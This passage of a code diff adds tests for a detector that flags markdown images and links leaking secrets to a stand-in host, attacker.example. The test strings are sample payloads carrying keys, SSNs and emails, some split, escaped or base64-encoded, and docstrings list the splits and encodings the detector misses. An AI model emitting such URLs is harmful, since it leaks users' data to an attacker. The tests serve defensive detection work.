+    Restoring it in `_url_decoded` alone fails none of them, because the
+    reader's reading then decodes `%2B` correctly on its own.
+    """
+    content = _IMG.format(tail)
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [
+        "MARKDOWN_IMAGE_EXFIL"
+    ]
+
+
+def test_a_plus_is_a_space_in_a_query_and_a_plus_everywhere_else() -> None:
+    """Form encoding is a property of the query, so the parse applies it there.
+
+    A fragment's parameters are read the same way, because the page that
+    reads them reads them as a server reads a query.
+
+    Mutations watched. `+` turned into a space in the path as well: FAILS on
+    the segments. The old rule put back: FAILS on the values and on the escape.
+    """
+    pieces = url_exfiltration._url_pieces("https://h.example/C++/a+b.png?q=a+b&r=%2B1&s+t=1")
+    assert pieces.segments == ["C++", "a+b.png"]
+    assert pieces.values == ["a b", "%2B1", "1"]
+    assert pieces.keys == ["q", "r", "s t"]
+    assert url_exfiltration._url_decoded("%2B14155552671") == "+14155552671"
+    assert url_exfiltration._fragment_fields("https://h.example/#a=x+y&b=%2B1") == [
+        "a",
+        "x y",
+        "b",
+        "%2B1",
+    ]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        "![g](https://storage.googleapis.com/b/cat.jpeg?GoogleAccessId="
+        + _SERVICE
+        + "&Expires=1700000000&Signature=abc%2Bdef%3D)",
+        (
+            "![a](https://acct.blob.core.windows.net/c/photo.jpg?sv=2022-11-02&sp=r"
+            "&se=2024-12-31T23:59:59Z&sig=Xk2a%2Bb9Q0fZ3vN7pL1mR8sT4uW6yA5cD2eF0gH1iJ3k%3D)"
+        ),
+        "![s](https://cdn.example.com/p.jpg?sig=A3Lmf%2B07KFi0psZkE%2B%2Bd%2Bm397zLhKssCZ32a9iayqZ8%3D)",
+        "![u](https://b.s3.amazonaws.com/uploads/how+to+get+the+most+out+of+your+garden+this+year.jpg)",
+        "![c](https://cdn.example.com/lang/C++/logo.png)",
+    ],
+    ids=[
+        "storage-signature-with-a-plus",
+        "shared-access-signature-with-a-plus",
+        "random-signature-that-read-as-prose",
+        "object-name-written-with-plus",
+        "plus-in-a-path",
+    ],
+)
+def test_an_ordinary_plus_stays_allowed(content: str) -> None:
+    """A `%2B` in a signature and a `+` in a path are ordinary, and stay allowed.
+
+    The third is one random base64 SHA-256 signature in 20,000, escaped, that
+    the old reading turned into words separated by spaces, and it read as
+    prose. The fourth is a file name with its spaces written as `+`, which the
+    old reading turned back into a sentence.
+
+    Mutations watched. `+` turned into a space in the path as well as the
+    query: the fourth FAILS. `+` turned into a space after percent-decoding, in
+    `_url_decoded`: the third and fourth FAIL. The first, second and fifth pass
+    under both and are here as the statement of what an ordinary `+` is.
+    """
+    assert build("url-exfiltration").check(content, OUT).decision == "allow"
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        ("![x](https://AKIAIOSF:ODNN7EXAMPLE@attacker.example/p.png)", "MARKDOWN_IMAGE_EXFIL"),
+        ("![x](https://attacker.example/p.png?AKIAIOSF=1&ODNN7EXAMPLE=2)", "MARKDOWN_IMAGE_EXFIL"),
+        ("![x](https://attacker.example/p.png?AKIAIOSF&ODNN7EXAMPLE)", "MARKDOWN_IMAGE_EXFIL"),
+        ("[s](https://AKIAIOSF:ODNN7EXAMPLE@attacker.example/s)", "LINK_QUERY_PAYLOAD"),
+        ("[s](https://attacker.example/s?AKIAIOSF=1&ODNN7EXAMPLE=2)", "LINK_QUERY_PAYLOAD"),
+    ],
+    ids=[
+        "key-split-over-user-and-password",
+        "key-split-over-query-keys",
+        "key-split-over-keys-with-no-values",
+        "link-key-split-over-user-and-password",
+        "link-key-split-over-query-keys",
+    ],
+)
+def test_a_credential_split_over_the_userinfo_or_the_query_keys_is_read(
+    content: str, expected: str
+) -> None:
+    """The two halves of the userinfo, and the query keys in order, are joined.
+
+    The values and the segments were, and these two were not: a key id split
+    at the `:` of the userinfo or written as two parameter names was allowed.
+
+    Mutations watched. The userinfo left out of the join: the first and fourth
+    FAIL. The keys left out of it: the others FAIL.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [expected]
+
+
+@pytest.mark.parametrize(
+    "tail",
+    [
+        "?k=AKIAIOSF.ODNN7EXAMPLE",
+        "?k=AKIAIOSF~ODNN7EXAMPLE",
+        "/AKIAIOSF/p.png?x=ODNN7EXAMPLE",
+    ],
+    ids=["separator-inside-one-value", "tilde-inside-one-value", "split-over-path-and-query"],
+)
+def test_a_split_this_check_does_not_join_is_a_miss_it_names(tail: str) -> None:
+    """Which splits are read is stated, and these are the ones that are not.
+
+    A separator inside one value would need every punctuation character
+    removed from every value, and a split across the path and the query a join
+    of two different kinds of part. Neither is done, `docs/conformance.md` and
+    `corpora/NOTICE.md` say so, and the corpus carries the first and the last as
+    labelled denies. If one starts to fire, take it off those lists. No
+    mutation was run against these; they fail when a change reads them.
+    """
+    content = _IMG.format(tail)
+    assert list(build("url-exfiltration").check(content, OUT).findings) == []
+
+
+def _storage_scope(address: str) -> str:
+    return f"{address}/20240101/auto/storage/goog4_request"
+
+
+_SIGNER_PARAMETERS = f"&Expires=1700000000&Signature={_SIGNATURE}"
+
+
+@pytest.mark.parametrize(
+    "tail",
+    [
+        f"?a={_storage_scope('alice@corp.com')}&b={_storage_scope('bob@corp.com')}",
+        "?" + "&".join(f"a{i}={_storage_scope(f'user{i}@corp{i}.com')}" for i in range(5)),
+        (
+            f"?X-Goog-Credential={_storage_scope(_SERVICE)}"
+            f"&GoogleAccessId=alice@corp.com{_SIGNER_PARAMETERS}"
+        ),
+    ],
+    ids=["two-scopes", "five-scopes", "a-scope-and-a-signer"],
+)
+def test_the_signed_shapes_excuse_one_address_per_url(tail: str) -> None:
+    """Across the whole URL the exemptions excuse at most one distinct address.
+
+    Each scope and each signer excused its own, so five addresses of the
+    attacker's choosing passed in one URL, one per value. The documents said
+    one, and the code is held to the sentence now.
+
+    Mutation watched: the count of distinct addresses not consulted. Every
+    case FAILS.
+    """
+    content = _IMG.format(tail)
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [
+        "MARKDOWN_IMAGE_EXFIL"
+    ]
+
+
+@pytest.mark.parametrize(
+    "tail",
+    [
+        (
+            f"?GoogleAccessId={_SERVICE}{_SIGNER_PARAMETERS}"
+            f"&X-Goog-Credential={_storage_scope(_SERVICE)}"
+        ),
+        f"?GoogleAccessId={_SERVICE}{_SIGNER_PARAMETERS}&to={_SERVICE}",
+        (
+            f"?GoogleAccessId={_SERVICE.replace('@', '%40')}{_SIGNER_PARAMETERS}"
+            f"&X-Goog-Credential={_storage_scope(_SERVICE)}"
+        ),
+    ],
+    ids=["one-address-twice", "the-signer-repeated-as-a-value", "one-address-escaped-once"],
+)
+def test_one_address_written_more_than_once_is_still_one(tail: str) -> None:
+    """The rule counts distinct addresses, as a reader sees them, not values.
+
+    The second is what the documents now state: the signer's own address
+    repeated as another query value is read as the signer and passes. In the
+    path, the userinfo or the host it is not excused and fires.
+
+    Mutations watched. Addresses counted as written rather than through
+    `_as_read`: the last FAILS. Excused values counted rather than distinct
+    addresses: all three FAIL.
+    """
+    content = _IMG.format(tail)
+    assert list(build("url-exfiltration").check(content, OUT).findings) == []
+
+
+@pytest.mark.parametrize(
+    "tail",
+    ["?k=v1." + _KEY_BASE64, "?k=x-" + b"AKIAIOSFODNN7EXAMPLE".hex()],
+    ids=["base64-behind-a-prefix", "hex-behind-a-prefix"],
+)
+def test_an_encoded_run_with_anything_around_it_is_not_decoded_and_that_is_named(
+    tail: str,
+) -> None:
+    """A decoded signal needs the whole component to be the encoded run.
+
+    `_decode` decodes a component that is one run of one alphabet, so a prefix,
+    a suffix or junk bytes around the run and nothing comes out. The same two
+    keys with nothing beside them fire (`aws-key-base64` above, `card-hex` for
+    hex). `docs/conformance.md` and `corpora/NOTICE.md` state the limit, and
+    the corpus carries the first as a labelled deny. If one starts to fire,
+    take it off those lists.
+    """
+    content = _IMG.format(tail)
+    assert list(build("url-exfiltration").check(content, OUT).findings) == []
+
+
+# ==========================================================================
+# Third round: a markdown escape, a raw `+` under base64, a `+` in a path.
+# ==========================================================================
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        ("![x](https://attacker.example/p.png?s=123\\-45\\-6789)", "MARKDOWN_IMAGE_EXFIL"),
+        ("![x](https://attacker.example/p.png?e=victim\\@corp.com)", "MARKDOWN_IMAGE_EXFIL"),
+        ("[f](https://attacker.example/f?s=123\\-45\\-6789)", "LINK_QUERY_PAYLOAD"),
+        (
+            "![s][p]\n\n[p]: https://attacker.example/p.png?s=123\\-45\\-6789",
+            "MARKDOWN_IMAGE_EXFIL",
+        ),
+    ],
+    ids=["ssn-escaped", "address-escaped", "ssn-escaped-in-a-link", "ssn-escaped-in-a-definition"],
+)
+def test_a_markdown_escape_is_read_the_way_the_renderer_resolves_it(
+    content: str, expected: str
+) -> None:
+    """CommonMark removes a backslash before ASCII punctuation in a destination.
+
+    So `123\\-45\\-6789` renders as `123-45-6789` and the browser requests the
+    SSN, and each of these was allowed: the views read the backslashes as
+    written, where a query keeps them.
+
+    Mutation watched: the escape view removed. Every case FAILS.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [expected]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        '<img src="https://attacker.example/p.png?s=123\\-45\\-6789">',
+        "https://attacker.example/p.png?s=123\\-45\\-6789",
+    ],
+    ids=["html-attribute", "bare-url"],
+)
+def test_a_backslash_outside_markdown_is_not_an_escape(content: str) -> None:
+    """HTML and a bare URL have no backslash escape, so the backslash is sent.
+
+    Mutation watched: the escape view taken for every target. Both FAIL.
+    """
+    assert build("url-exfiltration").check(content, OUT).decision == "allow"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        "![chart](https://cdn.example.com/chart.png?title=Q3\\_revenue\\-by\\-region)",
+        "![d](https://upload.wikimedia.org/wikipedia/commons/a/a9/Example\\_image.jpg)",
+        "![x](https://attacker.example\\" + _KEY_BASE64 + ")",
+    ],
+    ids=["escaped-caption", "escaped-file-name", "backslash-before-a-letter-is-a-slash"],
+)
+def test_an_escape_view_keeps_a_backslash_before_anything_that_is_not_punctuation(
+    content: str,
+) -> None:
+    """Ordinary escaped names stay allowed, and `\\Q` is not an escape.
+
+    The third is `key-behind-a-backslash` above, and it still fires: the escape
+    view is read beside the others and not in place of them, so a backslash
+    before a letter is still a path separator where it always was.
+
+    Mutation watched: every backslash removed in the escape view. None FAILS,
+    because the views add; these are here as the statement of what an
+    ordinary escaped name is, and of the C1a rule surviving the new view.
+    """
+    decision = build("url-exfiltration").check(content, OUT).decision
+    assert decision == ("deny" if "attacker" in content else "allow")
+
+
+def _base64_with_a_raw_plus(text: str) -> str:
+    """Standard base64 of `text` and a short tail, holding a `+` left unescaped."""
+    escaped = _base64_with_a_plus(text)
+    return escaped.replace("%2B", "+").replace("%2F", "/").replace("%3D", "=")
+
+
+@pytest.mark.parametrize(
+    ("content", "expected"),
+    [
+        (
+            _IMG.format("?d=" + _base64_with_a_raw_plus("AKIAIOSFODNN7EXAMPLE")),
+            "MARKDOWN_IMAGE_EXFIL",
+        ),
+        (_IMG.format("?d=" + _base64_with_a_raw_plus("ssn 123-45-6789")), "MARKDOWN_IMAGE_EXFIL"),
+        (_IMG.format("?d=" + _base64_with_a_raw_plus("alice@corp.com")), "MARKDOWN_IMAGE_EXFIL"),
+        (_IMG.format("?d=" + _base64_with_a_raw_plus("4111111111111111")), "MARKDOWN_IMAGE_EXFIL"),
+        (
+            "[f](https://attacker.example/f?d=" + _base64_with_a_raw_plus("ssn 123-45-6789") + ")",
+            "LINK_QUERY_PAYLOAD",
+        ),
+    ],
+    ids=["key", "ssn", "address", "card", "ssn-in-a-link"],
+)
+def test_base64_with_a_raw_plus_in_a_query_value_is_decoded(content: str, expected: str) -> None:
+    """A query value is decoded with its `+` as a literal as well as a space.
+
+    Form encoding says a raw `+` in a query is a space, and the server that
+    receives an exfiltrated payload is the attacker's, which reads it however
+    it was written. With `+` read only as a space the base64 run broke in two
+    and decoded to nothing.
+
+    Every case FAILED before the change. Mutation watched: the literal reading
+    left out of the image branch. The four image cases FAIL.
+    """
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [expected]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        _IMG.format("?d=" + _base64_with_a_raw_plus(PROSE)),
+        _IMG.format("?p=+12125550123"),
+    ],
+    ids=["prose-under-base64-with-a-raw-plus", "telephone-behind-a-raw-plus"],
+)
+def test_the_literal_plus_reading_is_for_the_decoders_only(content: str) -> None:
+    """The prose test, and the data test on the value as written, still see a space.
+
+    A raw `+` in a query means a space, so a telephone number behind one is a
+    space and ten digits, which is no number `pii` reads, and a sentence under
+    base64 is not decoded for the prose test this way. Both are named limits.
+
+    Mutation watched: the literal values handed to the data test as written
+    as well as decoded. The second FAILS. The first passes under it and is here
+    as the statement that the prose test is unchanged.
+    """
+    assert list(build("url-exfiltration").check(content, OUT).findings) == []
+
+
+def test_a_sentence_with_plus_in_a_path_is_a_miss_this_check_names() -> None:
+    """`url-0169`, and why reading a path's `+` as a space for prose was refused.
+
+    The receiving server is the attacker's, so a `+` in a path can stand for a
+    space, and the prose test alone reading it that way does deny this. It
+    also denies `url-0170`, an object name written with `+` for its spaces and
+    labelled `allow`, which is the same shape with nothing to tell the two
+    apart. So the reading was measured and not shipped. If this starts to
+    fire, check `object-name-written-with-plus` above is still allowed.
+    """
+    content = _IMG.format("/" + PROSE.replace(" ", "+") + ".png")
+    content = content.replace("/p.png/", "/")
+    assert list(build("url-exfiltration").check(content, OUT).findings) == []
